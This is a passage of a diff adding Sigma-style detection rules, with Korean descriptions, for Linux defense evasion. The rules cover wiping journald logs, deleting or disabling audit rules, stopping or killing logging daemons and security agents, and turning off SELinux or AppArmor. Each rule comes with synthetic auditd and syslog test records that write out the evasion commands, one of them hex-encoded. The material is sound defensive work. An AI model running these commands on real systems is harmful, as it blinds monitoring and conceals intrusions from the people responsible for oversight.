+        type=SYSCALL msg=audit(1764706574.082:8082): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8082 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706574.082:8082): argc=3 a0="sh" a1="-c" a2=75746D7064756D70202D72203C202F746D702F772E747874203E202F7661722F6C6F672F77746D70
+        type=CWD msg=audit(1764706574.082:8082): cwd="/root"
+        type=PATH msg=audit(1764706574.082:8082): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706574.082:8082):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706581.083:8083): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8083 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="utmpdump" exe="/usr/bin/utmpdump" key="exec"
+        type=EXECVE msg=audit(1764706581.083:8083): argc=2 a0="utmpdump" a1="/var/log/wtmp"
+        type=CWD msg=audit(1764706581.083:8083): cwd="/root"
+        type=PATH msg=audit(1764706581.083:8083): item=0 name="/usr/bin/utmpdump" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706581.083:8083):
+- key: lnx-journal-vacuum-tiny
+  title: systemd 저널 로그를 거의 전부 삭제
+  description: journalctl --vacuum-time/--vacuum-size 를 몇 초·몇 분 또는 아주 작은 크기로 지정해 저장된 시스템 로그를 거의 다 지웠다. 정상적인 정리는 보통 며칠·수백MB 단위다.
+  level: medium
+  tags: [attack.defense_evasion, attack.t1070.002]
+  falsepositives: [디스크가 꽉 찬 상황의 긴급 정리]
+  detection:
+    sel: {CommandLine|contains: journalctl}
+    sel_v: {CommandLine|re: '--vacuum-time[= ]?\d+(?:s|sec|m|min)?(?:\s|$)|--vacuum-size[= ]?\d+[KkBb]?(?:\s|$)|--vacuum-files[= ]?1(?:\s|$)'}
+    condition: sel and sel_v
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706588.084:8084): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8084 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="journalctl" exe="/usr/bin/journalctl" key="exec"
+        type=EXECVE msg=audit(1764706588.084:8084): argc=2 a0="journalctl" a1="--vacuum-time=1s"
+        type=CWD msg=audit(1764706588.084:8084): cwd="/root"
+        type=PATH msg=audit(1764706588.084:8084): item=0 name="/usr/bin/journalctl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706588.084:8084):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/journalctl --rotate --vacuum-size=1K'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706595.085:8085): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8085 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="journalctl" exe="/usr/bin/journalctl" key="exec"
+        type=EXECVE msg=audit(1764706595.085:8085): argc=2 a0="journalctl" a1="--vacuum-time=14d"
+        type=CWD msg=audit(1764706595.085:8085): cwd="/root"
+        type=PATH msg=audit(1764706595.085:8085): item=0 name="/usr/bin/journalctl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706595.085:8085):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706602.086:8086): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8086 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="journalctl" exe="/usr/bin/journalctl" key="exec"
+        type=EXECVE msg=audit(1764706602.086:8086): argc=2 a0="journalctl" a1="--vacuum-size=500M"
+        type=CWD msg=audit(1764706602.086:8086): cwd="/root"
+        type=PATH msg=audit(1764706602.086:8086): item=0 name="/usr/bin/journalctl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706602.086:8086):
+- key: lnx-auditctl-delete-rules
+  title: 감사 규칙 전체 삭제 (auditctl -D)
+  description: auditctl -D 로 설정된 감사(audit) 규칙을 모두 지웠다. 이후 파일 변경·명령 실행이 기록되지 않는다.
+  level: high
+  tags: [attack.defense_evasion, attack.t1562.012]
+  falsepositives: [감사 규칙을 다시 읽어 들이는 스크립트(보통 바로 뒤에 -R 로 다시 적용)]
+  detection:
+    sel: {CommandLine|re: '^(?:\S*/)?(?:auditctl)(?=\s|$).*\s-D(?:\s|$)'}
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706609.087:8087): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8087 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="auditctl" exe="/usr/sbin/auditctl" key="exec"
+        type=EXECVE msg=audit(1764706609.087:8087): argc=2 a0="auditctl" a1="-D"
+        type=CWD msg=audit(1764706609.087:8087): cwd="/root"
+        type=PATH msg=audit(1764706609.087:8087): item=0 name="/usr/sbin/auditctl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706609.087:8087):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/sbin/auditctl -D'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706616.088:8088): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8088 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="auditctl" exe="/usr/sbin/auditctl" key="exec"
+        type=EXECVE msg=audit(1764706616.088:8088): argc=2 a0="auditctl" a1="-l"
+        type=CWD msg=audit(1764706616.088:8088): cwd="/root"
+        type=PATH msg=audit(1764706616.088:8088): item=0 name="/usr/sbin/auditctl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706616.088:8088):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706623.089:8089): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8089 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="auditctl" exe="/usr/sbin/auditctl" key="exec"
+        type=EXECVE msg=audit(1764706623.089:8089): argc=2 a0="auditctl" a1="-s"
+        type=CWD msg=audit(1764706623.089:8089): cwd="/root"
+        type=PATH msg=audit(1764706623.089:8089): item=0 name="/usr/sbin/auditctl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706623.089:8089):
+- key: lnx-auditctl-disable
+  title: 감사 기능 끄기 (auditctl -e 0)
+  description: auditctl -e 0 으로 리눅스 감사 기능 자체를 껐다. 침입자가 행동 기록을 막는 결정적인 단계다.
+  level: high
+  tags: [attack.defense_evasion, attack.t1562.012]
+  detection:
+    sel: {CommandLine|re: '^(?:\S*/)?(?:auditctl)(?=\s|$).*\s-e\s*0(?:\s|$)'}
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706630.090:8090): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8090 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="auditctl" exe="/usr/sbin/auditctl" key="exec"
+        type=EXECVE msg=audit(1764706630.090:8090): argc=3 a0="auditctl" a1="-e" a2="0"
+        type=CWD msg=audit(1764706630.090:8090): cwd="/root"
+        type=PATH msg=audit(1764706630.090:8090): item=0 name="/usr/sbin/auditctl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706630.090:8090):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/sbin/auditctl -e 0'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706637.091:8091): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8091 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="auditctl" exe="/usr/sbin/auditctl" key="exec"
+        type=EXECVE msg=audit(1764706637.091:8091): argc=3 a0="auditctl" a1="-e" a2="1"
+        type=CWD msg=audit(1764706637.091:8091): cwd="/root"
+        type=PATH msg=audit(1764706637.091:8091): item=0 name="/usr/sbin/auditctl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706637.091:8091):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706644.092:8092): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8092 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="auditctl" exe="/usr/sbin/auditctl" key="exec"
+        type=EXECVE msg=audit(1764706644.092:8092): argc=3 a0="auditctl" a1="-e" a2="2"
+        type=CWD msg=audit(1764706644.092:8092): cwd="/root"
+        type=PATH msg=audit(1764706644.092:8092): item=0 name="/usr/sbin/auditctl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706644.092:8092):
+- key: lnx-stop-logging-service-cmd
+  title: 로그·감사 서비스 중지 명령
+  description: systemctl/service 로 auditd, rsyslog, journald, syslog-ng 같은 기록 서비스를 멈추거나(stop) 끄거나(disable/mask) 했다. 이후 침입 행위가 기록되지 않는다.
+  level: high
+  tags: [attack.defense_evasion, attack.t1562.012, attack.t1562.001]
+  detection:
+    sel:
+      CommandLine|contains: [systemctl, 'service ']
+    sel_a:
+      CommandLine|contains: [' stop', ' disable', ' mask', ' kill']
+    sel_s:
+      CommandLine|contains: [auditd, rsyslog, syslog-ng, systemd-journald, syslog.socket]
+    filter:
+      CommandLine|contains: [kill -s HUP, kill --signal=HUP, --signal=SIGHUP, -s SIGHUP]
+    condition: all of sel* and not filter
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706651.093:8093): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8093 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="systemctl" exe="/usr/bin/systemctl" key="exec"
+        type=EXECVE msg=audit(1764706651.093:8093): argc=3 a0="systemctl" a1="stop" a2="auditd"
+        type=CWD msg=audit(1764706651.093:8093): cwd="/root"
+        type=PATH msg=audit(1764706651.093:8093): item=0 name="/usr/bin/systemctl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706651.093:8093):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/systemctl mask rsyslog'}
+    - audit: |-
+        type=SYSCALL msg=audit(1764706658.094:8094): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8094 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706658.094:8094): argc=4 a0="/bin/sh" a1="/usr/sbin/service" a2="auditd" a3="stop"
+        type=CWD msg=audit(1764706658.094:8094): cwd="/root"
+        type=PATH msg=audit(1764706658.094:8094): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706658.094:8094):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706665.095:8095): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8095 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="systemctl" exe="/usr/bin/systemctl" key="exec"
+        type=EXECVE msg=audit(1764706665.095:8095): argc=3 a0="systemctl" a1="restart" a2="rsyslog"
+        type=CWD msg=audit(1764706665.095:8095): cwd="/root"
+        type=PATH msg=audit(1764706665.095:8095): item=0 name="/usr/bin/systemctl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706665.095:8095):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706672.096:8096): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8096 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="systemctl" exe="/usr/bin/systemctl" key="exec"
+        type=EXECVE msg=audit(1764706672.096:8096): argc=3 a0="systemctl" a1="status" a2="auditd"
+        type=CWD msg=audit(1764706672.096:8096): cwd="/root"
+        type=PATH msg=audit(1764706672.096:8096): item=0 name="/usr/bin/systemctl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706672.096:8096):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706679.097:8097): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8097 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="systemctl" exe="/usr/bin/systemctl" key="exec"
+        type=EXECVE msg=audit(1764706679.097:8097): argc=5 a0="systemctl" a1="kill" a2="-s" a3="HUP" a4="rsyslog.service"
+        type=CWD msg=audit(1764706679.097:8097): cwd="/root"
+        type=PATH msg=audit(1764706679.097:8097): item=0 name="/usr/bin/systemctl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706679.097:8097):
+- key: lnx-stop-security-agent
+  title: 보안 감시 에이전트 중지·제거
+  description: systemctl/service 로 Wazuh·Falco·osquery·ClamAV·fail2ban 같은 보안 감시 프로그램을 멈추거나 껐다. 침입자가 탐지를 피하려 먼저 하는 행동이다.
+  level: high
+  tags: [attack.defense_evasion, attack.t1562.001]
+  detection:
+    sel:
+      CommandLine|contains: [systemctl, 'service ']
+    sel_a:
+      CommandLine|contains: [' stop', ' disable', ' mask']
+    sel_s:
+      CommandLine|contains: [wazuh, ossec, falco, osqueryd, auditbeat, clamav, clamd, fail2ban, crowdsec, falcon-sensor, mdatp, aide]
+    condition: all of sel*
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706686.098:8098): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8098 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="systemctl" exe="/usr/bin/systemctl" key="exec"
+        type=EXECVE msg=audit(1764706686.098:8098): argc=3 a0="systemctl" a1="stop" a2="wazuh-agent"
+        type=CWD msg=audit(1764706686.098:8098): cwd="/root"
+        type=PATH msg=audit(1764706686.098:8098): item=0 name="/usr/bin/systemctl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706686.098:8098):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/systemctl disable --now fail2ban'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706693.099:8099): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8099 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="systemctl" exe="/usr/bin/systemctl" key="exec"
+        type=EXECVE msg=audit(1764706693.099:8099): argc=3 a0="systemctl" a1="restart" a2="fail2ban"
+        type=CWD msg=audit(1764706693.099:8099): cwd="/root"
+        type=PATH msg=audit(1764706693.099:8099): item=0 name="/usr/bin/systemctl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706693.099:8099):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706700.100:8100): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8100 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="systemctl" exe="/usr/bin/systemctl" key="exec"
+        type=EXECVE msg=audit(1764706700.100:8100): argc=3 a0="systemctl" a1="status" a2="clamav-daemon"
+        type=CWD msg=audit(1764706700.100:8100): cwd="/root"
+        type=PATH msg=audit(1764706700.100:8100): item=0 name="/usr/bin/systemctl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706700.100:8100):
+- key: lnx-kill-logging-daemon
+  title: 로그·감사 프로그램을 강제 종료
+  description: pkill/killall/kill 로 auditd, rsyslogd 같은 기록 프로그램을 강제로 죽였다. 서비스 관리자를 거치지 않고 기록을 끊는 수법이다.
+  level: high
+  tags: [attack.defense_evasion, attack.t1562.012]
+  detection:
+    sel:
+      Image|endswith: [/pkill, /killall, /kill]
+    sel_s:
+      CommandLine|contains: [auditd, rsyslogd, syslog-ng, journald, auditbeat, falco, osqueryd, wazuh]
+    filter:
+      CommandLine|contains: [-HUP, '-1 ', -s HUP, -USR1]
+    condition: sel and sel_s and not filter
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706707.101:8101): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8101 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="pkill" exe="/usr/bin/pkill" key="exec"
+        type=EXECVE msg=audit(1764706707.101:8101): argc=3 a0="pkill" a1="-9" a2="auditd"
+        type=CWD msg=audit(1764706707.101:8101): cwd="/root"
+        type=PATH msg=audit(1764706707.101:8101): item=0 name="/usr/bin/pkill" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706707.101:8101):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706714.102:8102): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8102 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="killall" exe="/usr/bin/killall" key="exec"
+        type=EXECVE msg=audit(1764706714.102:8102): argc=2 a0="killall" a1="rsyslogd"
+        type=CWD msg=audit(1764706714.102:8102): cwd="/root"
+        type=PATH msg=audit(1764706714.102:8102): item=0 name="/usr/bin/killall" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706714.102:8102):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706721.103:8103): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8103 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="killall" exe="/usr/bin/killall" key="exec"
+        type=EXECVE msg=audit(1764706721.103:8103): argc=3 a0="killall" a1="-HUP" a2="rsyslogd"
+        type=CWD msg=audit(1764706721.103:8103): cwd="/root"
+        type=PATH msg=audit(1764706721.103:8103): item=0 name="/usr/bin/killall" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706721.103:8103):
+- key: lnx-setenforce-permissive
+  title: SELinux 보호 끄기 (setenforce 0)
+  description: setenforce 0 으로 SELinux 를 허용(permissive) 모드로 바꿔 접근 통제를 멈췄다. 공격 도구가 막히지 않게 하려는 행동일 수 있다.
+  level: medium
+  tags: [attack.defense_evasion, attack.t1562.001]
+  falsepositives: [관리자의 일시적인 문제 해결]
+  detection:
+    sel: {CommandLine|re: '^(?:\S*/)?(?:setenforce)(?=\s|$)\s*(?:0|[Pp]ermissive)(?:\s|$)'}
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706728.104:8104): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8104 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="setenforce" exe="/usr/sbin/setenforce" key="exec"
+        type=EXECVE msg=audit(1764706728.104:8104): argc=2 a0="setenforce" a1="0"
+        type=CWD msg=audit(1764706728.104:8104): cwd="/root"
+        type=PATH msg=audit(1764706728.104:8104): item=0 name="/usr/sbin/setenforce" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706728.104:8104):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/sbin/setenforce Permissive'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706735.105:8105): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8105 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="setenforce" exe="/usr/sbin/setenforce" key="exec"
+        type=EXECVE msg=audit(1764706735.105:8105): argc=2 a0="setenforce" a1="1"
+        type=CWD msg=audit(1764706735.105:8105): cwd="/root"
+        type=PATH msg=audit(1764706735.105:8105): item=0 name="/usr/sbin/setenforce" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706735.105:8105):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706742.106:8106): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8106 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="getenforce" exe="/usr/sbin/getenforce" key="exec"
+        type=EXECVE msg=audit(1764706742.106:8106): argc=1 a0="getenforce"
+        type=CWD msg=audit(1764706742.106:8106): cwd="/root"
+        type=PATH msg=audit(1764706742.106:8106): item=0 name="/usr/sbin/getenforce" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706742.106:8106):
+- key: lnx-selinux-config-disable
+  title: SELinux 설정 파일을 비활성으로 변경
+  description: sed·echo 로 /etc/selinux/config 의 SELINUX 값을 disabled/permissive 로 바꿨다. 재부팅 뒤에도 보호가 꺼진 채로 남는다.
+  level: medium
+  tags: [attack.defense_evasion, attack.t1562.001]
+  detection:
+    sel: {CommandLine|contains: selinux/config}
+    sel_v: {CommandLine|re: 'SELINUX=(?:disabled|permissive)(?!.*SELINUX=)'}
+    sel_w:
+      CommandLine|contains: [sed -i, '>', 'tee ']
+    condition: all of sel*
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706749.107:8107): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8107 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="sed" exe="/usr/bin/sed" key="exec"
+        type=EXECVE msg=audit(1764706749.107:8107): argc=4 a0="sed" a1="-i" a2="s/SELINUX=enforcing/SELINUX=disabled/" a3="/etc/selinux/config"
+        type=CWD msg=audit(1764706749.107:8107): cwd="/root"
+        type=PATH msg=audit(1764706749.107:8107): item=0 name="/usr/bin/sed" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706749.107:8107):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706756.108:8108): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8108 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="grep" exe="/usr/bin/grep" key="exec"
+        type=EXECVE msg=audit(1764706756.108:8108): argc=3 a0="grep" a1="SELINUX=" a2="/etc/selinux/config"
+        type=CWD msg=audit(1764706756.108:8108): cwd="/root"
+        type=PATH msg=audit(1764706756.108:8108): item=0 name="/usr/bin/grep" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706756.108:8108):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706763.109:8109): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8109 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="sed" exe="/usr/bin/sed" key="exec"
+        type=EXECVE msg=audit(1764706763.109:8109): argc=4 a0="sed" a1="-i" a2="s/SELINUX=permissive/SELINUX=enforcing/" a3="/etc/selinux/config"
+        type=CWD msg=audit(1764706763.109:8109): cwd="/root"
+        type=PATH msg=audit(1764706763.109:8109): item=0 name="/usr/bin/sed" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706763.109:8109):
+- key: lnx-apparmor-disable
+  title: AppArmor 보호 끄기
+  description: aa-teardown 으로 AppArmor 프로필을 전부 내리거나 apparmor 서비스를 멈추고 껐다. 프로그램별 접근 통제가 사라진다.
+  level: medium
+  tags: [attack.defense_evasion, attack.t1562.001]
+  detection:
+    sel_td: {CommandLine|contains: aa-teardown}
+    sel_svc:
+      CommandLine|contains: [systemctl stop apparmor, systemctl disable apparmor, systemctl mask apparmor, service apparmor stop, systemctl disable --now apparmor]
+    condition: 1 of sel_*
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706770.110:8110): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8110 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706770.110:8110): argc=2 a0="/bin/sh" a1="/usr/sbin/aa-teardown"
+        type=CWD msg=audit(1764706770.110:8110): cwd="/root"
